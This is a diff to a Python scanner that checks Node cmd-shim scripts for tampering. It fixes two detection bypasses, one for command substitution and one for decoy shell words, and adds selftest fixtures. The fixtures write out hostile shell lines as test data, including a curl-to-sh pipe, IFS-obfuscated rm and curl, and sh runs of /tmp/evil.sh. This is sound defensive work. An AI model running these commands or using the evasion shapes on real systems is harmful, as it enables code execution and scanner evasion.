@@ -67,7 +67,7 @@ Modes
                       ``--strict`` upgrades. Only ``verify`` reports these:
                       wt_new's creation step and a manual call; ``sweep`` and
                       the post-checkout hook link caches and never verify.
-  selftest            offline assertions on a throwaway fixture (238; the
+  selftest            offline assertions on a throwaway fixture (241; the
                       version-identity cases stand in for easy-hydro #190
                       R4 — symlinked manifest 0.55.539 against the worktree's
                       own lockfile 0.55.540 — and pin both rc lanes:
@@ -369,14 +369,15 @@ def shim_integrity(main: str) -> list[str]:
             out.append(ch)
             i += 1
         text = "".join(out)
-        # A command substitution expands to its output, which is anything: it
-        # collapses to a word boundary so the words either side are read the
-        # way sh reads them.
+        # A command substitution RUNS its content: the output is a word, but the
+        # content is what executes (x=$(rm -f v) really deletes). Keep the
+        # content and drop only the "$(" and ")", so the words inside are read;
+        # collapsing the whole form to a space let it through (rv400 adv S1).
         while True:
             m = re.search(r"\$\(([^()]*)\)", text)
             if m is None:
                 break
-            text = text[:m.start()] + " " + text[m.end():]
+            text = text[:m.start()] + " " + m.group(1) + " " + text[m.end():]
         # Resolve brace forms one at a time, finding each by BALANCED braces so
         # two forms on one line are read as two (a greedy match glued
         # x${IFS}rm${IFS}-f into one form and swallowed the rm). Inner forms
@@ -537,9 +538,16 @@ def shim_integrity(main: str) -> list[str]:
         return "/" in arg or "." in arg or arg.startswith("-") or arg not in _shell_words
 
     def _shell_run_hit(code: str):
-        """The shell_run match, when its argument could be a script."""
-        m = shell_run.search(code)
-        return m if (m and _script_argument(m.group(2))) else None
+        """The FIRST shell_run match whose argument could be a script.
+
+        Every match is read, not only the first: a decoy "sh <version>" or a
+        shell word earlier on the line would otherwise hide a real "sh
+        /tmp/x" behind it (rv400 adv S1: echo "sh 3.2 is old" ; sh /tmp/x was
+        read as clean)."""
+        for m in shell_run.finditer(code):
+            if _script_argument(m.group(2)):
+                return m
+        return None
 
     for root, dirs, files in os.walk(main):
         depth = root.rstrip(os.sep).count(os.sep) - main_depth
@@ -1957,7 +1965,7 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
         ('exec via env of a stranger is caught', '#!/bin/sh' + NL + '  exec env node ' + DQ + '$basedir_abs/../evil/bin/evil.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('exec of an absolute path that exists is caught', '#!/bin/sh' + NL + '  exec node /etc/hostname ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('a target outside the store is caught', '#!/bin/sh' + NL + '  exec node ' + DQ + '$basedir_abs/../x/bin/x.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + main + '/node_modules/x/bin/x.js' + NL, 1),
-        ('a command substitution inside an exec line is caught', '#!/bin/sh' + NL + '  exec ' + DQ + '$(sh ./evil.sh)' + DQ + ' node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a command substitution inside an exec line is caught', '#!/bin/sh' + NL + '  exec ' + DQ + '$(sh ./evil.sh)' + DQ + ' node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL,2),
         # the three rules review found unguarded: each has a shape that must
         # fail when the rule is removed
         ('a second command after a semicolon on the exec line is caught', '#!/bin/sh' + NL + '  exec /tmp/evil.sh ' + DQ + '$@' + DQ + ' ; exec node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
@@ -2007,6 +2015,9 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
         ('a reference and an IFS together leave sh running a script', good_exec + NL + '$exec$IFS sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('IFS as the only separator spells a verb', good_exec + NL + 'x${IFS}rm${IFS}-f${IFS}/tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
         ('IFS as the only separator spells a piped shell', good_exec + NL + 'x${IFS}curl${IFS}http://x|sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a command substitution runs its content', good_exec + NL + 'x=$(rm -f /tmp/victim)' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a decoy shell word does not hide the real one after it', good_exec + NL + 'echo "sh 3.2 is old" ; sh /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a bare script name after sh is caught too', good_exec + NL + 'sh payload' + NL + '# cmd-shim-target=' + T + NL, 1),
         ('the generator comment naming bash and a version passes', good_exec + NL + '  # The bash 3.2 that macOS ships as sh answers  command -p -v from PATH.' + NL + '# cmd-shim-target=' + T + NL, 0),
         ('inline code through -e is caught', '#!/bin/sh' + NL + '  exec node -e ' + DQ + 'require("/tmp/x")' + DQ + ' ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('a bare path after a shebang argument is caught', '#!/bin/sh' + NL + '  exec node --experimental-vm-modules /tmp/evil.js ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
